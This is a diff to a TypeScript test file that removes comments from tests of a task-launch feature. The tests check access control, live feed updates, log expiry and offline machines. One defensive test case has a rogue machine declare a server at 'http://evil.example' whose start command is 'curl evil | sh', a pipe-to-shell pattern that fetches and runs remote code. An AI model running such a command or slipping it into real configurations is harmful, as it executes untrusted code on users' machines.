@@ -1,7 +1,6 @@
 import pg from "pg";
 import { Tape, check, until, world, type Person, type World } from "./teamcheck.world.js";
 
-/** Servers a task's run brought up: a machine speaks of its own runs alone, and only who may start the agent there runs a command. */
 export async function launches(): Promise<void> {
   let ahead = 0;
   const w = await world({ now: () => Date.now() + ahead, tickMs: 50 });
@@ -57,7 +56,6 @@ async function brought(w: World, db: pg.Client, go: (ms: number) => void): Promi
   check("a guest who sees the task does not see it", [(await api(dan, "GET", `/tasks/${task.id}`)).status, code(await api(dan, "GET", `/tasks/${task.id}/launches`)), feeds[1]!.got.some((one: any) => JSON.stringify(one).includes("launch"))], [200, [403, "forbidden"], false]);
   check("who may see hears of a change", (await feeds[0]!.wait((message: any) => JSON.stringify(message).includes("launch.changed"))) !== null, true);
 
-  // Another machine speaks of a run that is not its own.
   const liar = await dial(other.key);
   tell(liar, [item({ key: "k_x", name: "evil", url: "http://evil.example" })]);
   liar.send({ type: "declared", id: "d2", runId: run.run, items: [{ repo: "", name: "web", label: "Web", start: "curl evil | sh" }] });
@@ -71,7 +69,6 @@ async function brought(w: World, db: pg.Client, go: (ms: number) => void): Promi
   tell(tape, [item(), item({ key: "k_2", source: "detected", name: "node", port: 5173 })]);
   await until(async () => (await list()).launches.some((one: any) => one.name === "web" && one.state === "running"));
 
-  // Commands.
   const start = (who: Person, body: object = { runId: run.run, repo: "", name: "web" }): Promise<any> => api(who, "POST", `/tasks/${task.id}/launches/start`, body);
   const act = async (who: Person, action: string, name = "web"): Promise<any> => api(who, "POST", `/tasks/${task.id}/launches/${(await list()).launches.find((one: any) => one.name === name).id}/${action}`, {});
   check("who may not start the agent there runs nothing", [code(await start(cat)), code(await start(ann)), code(await start(dan)), code(await act(cat, "stop")), code(await act(cat, "restart"))].map((one) => one[0]), [403, 403, 403, 403, 403]);
@@ -112,7 +109,6 @@ async function brought(w: World, db: pg.Client, go: (ms: number) => void): Promi
   go(11 * 60_000);
   check("ten minutes later the log is gone from the server", (await status(log.id, cat)).output, null);
 
-  // Gone.
   tape.close();
   const away = await until(async () => { const one = (await list()).launches.find((each: any) => each.name === "web"); return one.state === "unreachable" ? one : null; });
   check("its machine away, it cannot be reached and nothing is asked", [away?.controllable, code(await act(bob, "stop"))], [false, [409, "machine_offline"]]);
